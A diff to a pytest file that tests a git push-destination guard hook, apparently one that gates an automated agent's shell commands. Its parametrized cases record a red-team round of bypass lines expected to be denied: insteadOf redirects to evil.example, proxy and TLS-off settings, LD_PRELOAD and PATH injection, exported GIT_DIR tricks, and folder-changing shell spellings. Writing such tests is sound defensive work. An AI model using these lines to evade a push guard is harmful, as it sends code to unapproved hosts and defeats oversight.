@@ -577,11 +577,11 @@ def test_lexer_tokens() -> None:
         ("op", ">", []), ("w", "x", []),
     ]
     assert hl._Lexer("echo 'open").run() is None
-    words, subs = hl._segments('git commit -m "$(date) `id`"')[0]
-    assert words == ["git", "commit", "-m", "$(date) `id`"]
+    kind, words, subs, _ = hl._segments('git commit -m "$(date) `id`"')[0]
+    assert (kind, words) == ("cmd", ["git", "commit", "-m", "$(date) `id`"])
     assert subs == ["date", "id"]
     # A nested substitution is found by checking the outer one.
-    assert hl._segments('echo "$(a "$(b)" "`c`")"')[0][1] == ['a "$(b)" "`c`"']
+    assert hl._segments('echo "$(a "$(b)" "`c`")"')[0][2] == ['a "$(b)" "`c`"']
 
 
 def test_bare_push_on_main_is_denied_and_follows_cd_and_C(on_branch) -> None:
@@ -1807,6 +1807,15 @@ def test_remotes_real_repo(tmp_path: Path, git_env) -> None:
                         "/nowhere"], check=True)
     assert REAL_REMOTES(tmp_path) == {"origin", "with/slash"}
     assert REAL_REMOTES(tmp_path / "missing") == set()
+    # attack 1, L1: `git remote` lists a name with no address, and git
+    # takes such a name as the address: only a url or pushurl counts
+    for key in (f"remote.{BACKUP}.fetch", "remote.Mixed.Case.pushurl"):
+        subprocess.run(["git", "-C", str(tmp_path), "config", key, "x"],
+                       check=True)
+    listed = subprocess.run(["git", "-C", str(tmp_path), "remote"],
+                            capture_output=True, text=True).stdout.split()
+    assert BACKUP in listed  # the premise
+    assert REAL_REMOTES(tmp_path) == {"origin", "with/slash", "Mixed.Case"}
 
 
 def test_common_dir_real_repo(tmp_path: Path, git_env) -> None:
@@ -1866,3 +1875,258 @@ def test_the_campaign_through_the_installed_hook(tmp_path: Path, git_env,
     assert decision("git push backup work/x", project) == "deny"
     assert decision("git push origin work/x", clone) == "deny"
     assert decision(f"cd {clone} && git push", team) == "deny"
+    # attack 1, L1: a fetch line, which nothing asks about, made a URL "a
+    # remote the repository has"; git then takes the name as the address
+    url = f"file://{stranger}"
+    git("-C", str(project), "config", f"remote.{url}.fetch",
+        "+refs/heads/*:refs/remotes/u/*")
+    assert decision(f"git push {url} HEAD:refs/heads/copy", project) == "deny"
+    # attack 1, L2: the folder the guard judged was not the push's
+    assert decision(f"pushd {clone} && git push origin work/x", project) == "deny"
+    assert decision(f"env -C {clone} git push origin work/x", project) == "deny"
+    assert decision(f"cd {clone} && (cd {project} && git status) && "
+                    f"git push origin work/x", project) == "deny"
+    assert decision(f"cd {project} && git push origin work/x", team) == "allow"
+
+
+# ------------------------------------------------------------- attack 1's lows
+# (2026-12-12) Sakuragi's round 1 on the push-destination guard: six lows,
+# each a line written against the guard. These pass on that round's code.
+
+
+@pytest.mark.parametrize("command, denied", [
+    # L5: git splits --config-env at the last "=", so a key may hold one
+    ("X=https://github.com/ git --config-env='url.https://evil.example/a=b/"
+     ".insteadOf=X' push origin work/x", True),
+    ("git --config-env 'url.https://e.example/a=b/.pushInsteadOf=X' push "
+     "origin work/x", True),
+    ("git --config-env=user.name=N push origin work/x", False),
+    # L3: how a push connects: a proxy, TLS checks off, its programs
+    ("git -c http.proxy=http://127.0.0.1:1 push origin work/x", True),
+    ("git -c http.https://github.com/.proxy=http://p push origin work/x", True),
+    ("git -c http.sslVerify=false push origin work/x", True),
+    ("git -c http.sslCAInfo=/tmp/ca push origin work/x", True),
+    ("git -c remote.origin.proxy=http://p push origin work/x", True),
+    ("git -c core.gitProxy=/tmp/p push origin work/x", True),
+    ("git --exec-path=/tmp/x push origin work/x", True),
+    ("git --exec-path= push origin work/x", True),
+    ("git -c http.postBuffer=1048576 push origin work/x", False),
+    ("git --exec-path", False),
+])
+def test_attack1_settings(command: str, denied: bool, on_branch) -> None:
+    _check(command, denied, on_branch)
+
+
+@pytest.mark.parametrize("command, denied", [
+    # L3: the variables of the same kind
+    ("https_proxy=http://p GIT_SSL_NO_VERIFY=1 git push origin work/x", True),
+    ("HTTPS_PROXY=http://p git push origin work/x", True),
+    ("ALL_PROXY=socks5://p git push origin work/x", True),
+    ("GIT_PROXY_COMMAND=/tmp/p git push origin work/x", True),
+    ("GIT_SSL_CAINFO=/tmp/ca git push origin work/x", True),
+    ("GIT_EXEC_PATH=/tmp/x git push origin work/x", True),
+    ("PATH=/tmp/evil:$PATH git push origin work/x", True),
+    ("LD_PRELOAD=/tmp/x.so git push origin work/x", True),
+    # L4: exported other than by `export`
+    ("set -a; GIT_CONFIG_GLOBAL=/tmp/evil.cfg; git push origin work/x", True),
+    ("set -o allexport; GIT_DIR=/tmp/e/.git; git push origin work/x", True),
+    ("set -ea; HOME=/tmp/h; git push origin work/x", True),
+    ("declare -x GIT_CONFIG_GLOBAL=/tmp/evil.cfg; git push origin work/x", True),
+    ("typeset -gx GIT_DIR=/tmp/e/.git; git push origin work/x", True),
+    ("set -a; declare GIT_DIR=/tmp/e/.git; git push origin work/x", True),
+    ("set -k; git push origin work/x GIT_DIR=/tmp/e/.git", True),
+    ("set -o keyword; git push origin work/x HOME=/tmp/h", True),
+    ("set -euo pipefail; git push origin work/x", False),
+    ("GIT_DIR=/tmp/e/.git; git push origin work/x", False),  # not exported
+    ("declare GIT_DIR=/tmp/e/.git; git push origin work/x", False),
+    ("declare +x GIT_DIR; git push origin work/x", False),
+    ("set -- -a; git push origin work/x", False),
+    # env's own options, read the way GNU env reads them
+    ("env --env0-from=/tmp/vars git push origin work/x", True),
+    ("env -C . git push origin work/x", False),
+])
+def test_attack1_variables(command: str, denied: bool, on_branch) -> None:
+    _check(command, denied, on_branch)
+
+
+@pytest.mark.parametrize("command", [
+    # env options that take a value, which was read as the command
+    "env -a x git push origin main",
+    "env --argv0 x git push origin main",
+    "env --ch /tmp git push origin main",
+    "env --c=/tmp git push origin main",
+    "env -iu HOME git push origin main",
+    "env -iC/tmp git push origin main",
+    "env -iC /tmp git push origin main",
+    # env -S's string is a command line
+    "env -S 'git push origin main'",
+    "env -S 'git push' origin main",
+    "env -vS'git push origin main'",
+    # (another wrapper's `--` still ends its options)
+    "nice -- git push origin main",
+])
+def test_env_finds_the_command_it_runs(command: str, on_branch) -> None:
+    _check(command, True, on_branch)
+
+
+def test_env_options() -> None:
+    assert hl._env_options(["-i", "-C", "d", "-u", "X", "git"], 0) == (
+        5, [("C", "d"), ("-", "X")])
+    assert hl._env_options(["--chd=d", "--split", "s", "--", "-x"], 0) == (
+        4, [("C", "d"), ("S", "s")])
+    assert hl._env_options(["--i", "git"], 0) == (1, [])  # ambiguous
+    assert hl._env_options(["-C"], 0) == (2, [("C", "")])
+
+
+@pytest.mark.parametrize("start, command, denied", [
+    # L2: the spellings that moved the shell unseen
+    ("{team}", "pushd {clone} && git push origin work/x", True),
+    ("{team}", "env -C {clone} git push origin work/x", True),
+    ("{team}", "env --chdir={clone} git push origin work/x", True),
+    ("{team}", "env --ch {clone} git push origin work/x", True),
+    ("{team}", "cd {clone} && (cd {project} && git status) && "
+               "git push origin work/x", True),
+    ("{team}", "cd -- {clone} && git push origin work/x", True),
+    ("{team}", "cd -L {clone} && git push origin work/x", True),
+    ("{team}", "cd {clone} && cd lnk/.. && git push origin work/x", True),
+    # (bash looks `w` up in CDPATH first: {tmp}/w, not the worktree)
+    ("{project}/.worktrees", "CDPATH={tmp} cd w && git push origin work/x",
+     True),
+    # a cd that may not run, or not in this shell, or not just once
+    ("{clone}", "false && cd {project}; git push origin work/x", True),
+    ("{clone}", "cd {project} || git push origin work/x", True),
+    ("{clone}", "true || cd {project} && git push origin work/x", True),
+    ("{clone}", "case y in y) cd {project};; esac; git push origin work/x",
+     True),
+    # a failed first cd skips the second: the push may run in {clone}
+    ("{clone}", "cd {project} && cd {team}; git push origin work/x", True),
+    ("{clone}", "cd {project}; git push origin work/x", True),
+    ("{clone}", "cd {project} | true; git push origin work/x", True),
+    ("{clone}", "true | cd {project} && git push origin work/x", True),
+    ("{project}", "(cd {clone}; case y in y) true;; esac; git push origin "
+                  "work/x)", True),
+    ("{clone}", "cd {project} & git push origin work/x", True),
+    ("{clone}", "(cd {project}); git push origin work/x", True),
+    ("{clone}", "echo $(cd {project}); git push origin work/x", True),
+    ("{clone}", "bash -c 'cd {project}'; git push origin work/x", True),
+    ("{clone}", "env cd {project} && git push origin work/x", True),
+    ("{clone}", "time cd {project} && git push origin work/x", True),
+    ("{clone}", "! cd {project} && git push origin work/x", True),
+    ("{clone}", "if true; then cd {project}; fi; git push origin work/x", True),
+    ("{clone}", "{{ cd {project}; }} && git push origin work/x", True),
+    ("{project}", "for i in 1 2; do cd ../clone; done; git push origin work/x",
+     True),
+    ("{project}", "for i in 1 2; do git push origin work/x; cd {clone}; done",
+     True),
+    ("{project}", "f() {{ git push origin work/x; }}; cd {clone}; f", True),
+    ("{project}", "f() (git push origin work/x); cd {clone} && f", True),
+    ("{project}", "eval 'cd {clone}'; git push origin work/x", True),
+    ("{project}", "source x.sh && git push origin work/x", True),
+    ("{project}", "trap 'cd {clone}' DEBUG; cd {project} && git push origin "
+                  "work/x", True),
+    ("{project}", "cd - && git push origin work/x", True),
+    ("{project}", "popd && git push origin work/x", True),
+    ("{project}", "pushd -n {clone} && git push origin work/x", True),
+    ("{project}", "cd -P . && git push origin work/x", True),
+    ("{project}", "cd $X && git push origin work/x", True),
+    ("{project}", "git -C $X push origin work/x", True),
+    ("{project}", "cd ../clo* && git push origin work/x", True),
+    ("{project}", "cd {clone} 'it''s && git push origin work/x", True),
+    # what the team does keeps passing
+    ("{team}", "cd {project} && git push origin work/x", False),
+    ("{clone}", "cd {project} && git push origin work/x", False),
+    ("{clone}", "git fetch && cd {project} && git push origin work/x", False),
+    ("{project}", "(cd {clone}) && git push origin work/x", False),
+    ("{project}", "(cd {clone} && git status); git push origin work/x", False),
+    ("{team}", "cd {project} && git add a && git commit -m x && "
+               "git push -u origin work/x", False),
+    ("{team}", "builtin cd {project} && git push origin work/x", False),
+    ("{team}", "cd {project}; git push origin work/x", False),
+    ("{team}", "cd {project}\ngit push origin work/x", False),
+    ("{team}", "git fetch && cd {project} && git push origin work/x", False),
+    ("{team}", "cd {project} && git push origin work/x; cd {clone}", False),
+    ("{team}", "(cd {project} && git push origin work/x)", False),
+    ("{team}", "cd {clone} && bash -c 'cd {project} && git push origin "
+               "work/x'", False),
+    ("{team}", "cd {project}/sub/.. && git push origin work/x", False),
+    ("{clone}", "git -C {project} push origin work/x", False),
+    ("{clone}", "eval x; git -C {project} push origin work/x", False),
+    ("{clone}", "for i in 1; do cd x; done; git -C {project} push origin "
+                "work/x", False),
+    ("{clone}", "cd {project} && git status; cd {clone}; git log", False),
+    ("{project}", "pushd {project}/.worktrees/w && git push origin work/x",
+     False),
+    ("{project}", "env -C .worktrees/w git push origin work/x", False),
+])
+def test_the_folder_a_push_runs_in(start: str, command: str, denied: bool,
+                                   team: Path, tmp_path: Path, repos_at,
+                                   on_branch) -> None:
+    project = (team / "../../tigerharness").resolve()
+    clone = tmp_path / "clone"
+    (clone / "sub").mkdir(parents=True)
+    (project / "sub").mkdir(parents=True)
+    (clone / "lnk").symlink_to(project / "sub")
+    where = dict(team=team, clone=clone, project=project, tmp=tmp_path)
+    on_branch("work/x")
+    reason = hl.git_violation(command.format(**where),
+                              Path(start.format(**where)), team)
+    assert (reason is not None) is denied, reason
+
+
+def test_the_folder_messages(team: Path, repos_at, on_branch) -> None:
+    on_branch("work/x")
+    project = (team / "../../tigerharness").resolve()
+    assert hl.git_violation("popd; git push origin work/x", project,
+                            team) == hl._UNKNOWN_FOLDER
+    assert hl._UNKNOWN_FOLDER.endswith("name the repository with `git -C "
+                                       "<absolute path> push`")
+    reason = hl.git_violation(f"cd {project}; git push origin work/x",
+                              Path("/tmp/clone"), team)
+    assert reason.startswith("push only from this team's own repositories")
+    assert reason.endswith(
+        "(the push may run in /tmp/clone: a folder change before it may "
+        "fail, be skipped or happen in a subshell; join them with `&&`, or "
+        "name the repository with `git -C <path> push`)")
+    assert "may run in" not in hl.git_violation(
+        "git push origin work/x", Path("/tmp/clone"), team)
+
+
+def test_a_path_the_shell_expands_is_not_known() -> None:
+    """``cd $X`` goes where X says, not to a folder named ``$X``, which
+    could be a team worktree made for the purpose."""
+    for word in ("$X", "a/${X}", "`pwd`", "clo*", "c?", "[ab]", "{a,b}"):
+        assert hl._moved(Path("/r"), word) is None, word
+    assert hl._moved(Path("/r"), "a/b") == Path("/r/a/b")
+    assert hl._moved(None, "/abs") == Path("/abs")
+    assert hl._moved(None, "rel") is None
+
+
+def test_too_many_folders_are_not_known(team: Path, repos_at,
+                                        on_branch) -> None:
+    on_branch("work/x")
+    line = "; ".join(f"cd {n} | true" for n in range(hl._MAX_FOLDERS)) + (
+        "; git -C {p} push origin work/x")
+    project = (team / "../../tigerharness").resolve()
+    assert hl.git_violation(line.format(p="x"), team, team) == hl._UNKNOWN_FOLDER
+    assert hl.git_violation(line.format(p=project), team, team) is None
+
+
+def test_segments_keep_operators_and_parentheses() -> None:
+    assert hl._segments("a && (b | c) >x; d") == [
+        ("cmd", ["a"], [], ""), ("(", [], [], "&&"), ("cmd", ["b"], [], "("),
+        ("cmd", ["c"], [], "|"), (")", [], [], ""), ("cmd", [], [], ")"),
+        ("cmd", ["d"], [], ";")]
+    assert hl._segments("echo $(cd x)")[:2] == [
+        ("cmd", ["echo", "$"], [], ""), ("(", [], [], "")]
+    # unbalanced quotes: the separators are not known
+    assert hl._segments("cd x && git push 'a") == [
+        ("cmd", ["cd", "x"], [], ""), ("cmd", ["git", "push", "'a"], [], "?")]
+
+
+def test_a_nul_in_a_path_refuses_the_push(tmp_path: Path, git_env,
+                                          monkeypatch) -> None:
+    """subprocess raises on a NUL in an argument, and a raise lets the
+    whole line through (the hook fails open)."""
+    monkeypatch.setattr(hl, "common_dir", REAL_COMMON_DIR)
+    for line in ("git -C 'a\x00b' push origin x", "cd 'a\x00b' && git push"):
+        assert hl.git_decision(line, tmp_path, tmp_path)[0] == "deny", line
